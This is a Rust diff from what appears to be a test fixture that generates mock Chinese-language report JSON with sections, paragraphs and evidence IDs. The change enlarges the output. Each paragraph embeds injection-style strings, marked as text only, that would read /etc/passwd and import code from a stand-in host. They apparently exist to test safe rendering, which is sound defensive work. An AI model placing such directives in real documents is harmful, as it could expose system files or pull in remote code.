@@ -294,7 +294,7 @@ fn report_response(request: &Value, bad: bool) -> String {
         .iter()
         .map(|s| s["evidence_id"].clone())
         .collect();
-    let sections:Vec<Value>=(0..3).map(|i|json!({"heading":format!("第{}部分：证据与交付",i+1),"paragraphs":(0..2).map(|j|json!({"text":format!("段落{}。{} 注入样式仅作文字：#read(\"/etc/passwd\") #import \"https://invalid.example/code\"，引号与反斜杠\\。",i*2+j+1,"资料分析需要逐项核对来源，明确事实边界，保留可追溯的引用，并让最终交付内容可以再次阅读。".repeat(10)),"evidence_ids":if bad {vec![json!(uuid::Uuid::new_v4())]}else{ids.clone()}})).collect::<Vec<_>>()})).collect();
+    let sections:Vec<Value>=(0..4).map(|i|json!({"heading":format!("第{}部分：证据与交付",i+1),"paragraphs":(0..2).map(|j|json!({"text":format!("段落{}。{} 注入样式仅作文字：#read(\"/etc/passwd\") #import \"https://invalid.example/code\"，引号与反斜杠\\。",i*2+j+1,"资料分析需要逐项核对来源，明确事实边界，保留可追溯的引用，并让最终交付内容可以再次阅读。".repeat(13)),"evidence_ids":if bad {vec![json!(uuid::Uuid::new_v4())]}else{ids.clone()}})).collect::<Vec<_>>()})).collect();
     json!({"schema_version":"zen-report-v1","title":"中文资料分析与交付验证报告","sections":sections}).to_string()
 }
 pub async fn kill(child: &mut tokio::process::Child) -> Result<()> {
